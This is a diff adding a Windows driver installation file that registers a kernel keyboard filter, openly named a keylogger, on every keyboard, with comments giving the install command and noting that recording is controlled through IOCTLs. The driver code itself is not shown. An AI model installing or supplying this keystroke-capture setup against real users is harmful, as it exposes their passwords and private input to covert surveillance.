@@ -1,0 +1,60 @@
+; keylogger.inf — Installs keyloggerflt.sys as an UpperFilter on the Keyboard
+; device class. After install + reboot, the driver auto-attaches to every PnP
+; keyboard arrival via AddDevice. Usermode controls recording via IOCTLs to
+; \\.\KeyLoggerFlt.
+;
+; Install (admin elevated, with test signing on the target machine):
+;   pnputil /add-driver keylogger.inf /install
+; Reboot for already-enumerated keyboards to pick up the new filter.
+
+[Version]
+Signature   = "$WINDOWS NT$"
+Class       = Keyboard
+ClassGUID   = {4D36E96B-E325-11CE-BFC1-08002BE10318}
+Provider    = %ManufacturerName%
+DriverVer   = 05/11/2026,1.0.0.0
+CatalogFile = keylogger.cat
+PnpLockdown = 1
+
+[DestinationDirs]
+DefaultDestDir = 12             ; %WINDIR%\System32\Drivers
+
+[SourceDisksNames]
+1 = %DiskName%,,,""
+
+[SourceDisksFiles]
+keyloggerflt.sys = 1,,
+
+[Manufacturer]
+%ManufacturerName% = Standard,NT$ARCH$
+
+[Standard.NT$ARCH$]
+; Class filter — no hardware ID, attaches via UpperFilters registration.
+
+[DefaultInstall.NT$ARCH$]
+CopyFiles = Drivers_Dir
+AddReg    = AddReg_KeyboardUpperFilter
+
+[DefaultInstall.NT$ARCH$.Services]
+AddService = keyloggerflt,,Service_Inst
+
+[Drivers_Dir]
+keyloggerflt.sys
+
+; FLG_ADDREG_TYPE_MULTI_SZ (0x00010000) | FLG_ADDREG_APPEND (0x00000008)
+[AddReg_KeyboardUpperFilter]
+HKLM,"SYSTEM\CurrentControlSet\Control\Class\{4D36E96B-E325-11CE-BFC1-08002BE10318}",\
+    UpperFilters,0x00010008,"keyloggerflt"
+
+[Service_Inst]
+DisplayName    = %ServiceName%
+ServiceType    = 1                                  ; SERVICE_KERNEL_DRIVER
+StartType      = 3                                  ; SERVICE_DEMAND_START
+ErrorControl   = 1                                  ; SERVICE_ERROR_NORMAL
+ServiceBinary  = %12%\keyloggerflt.sys
+LoadOrderGroup = Keyboard Class
+
+[Strings]
+ManufacturerName = "Eliran Research"
+DiskName         = "KeyLogger Filter Installation Disk"
+ServiceName      = "KeyLogger Keyboard Filter"
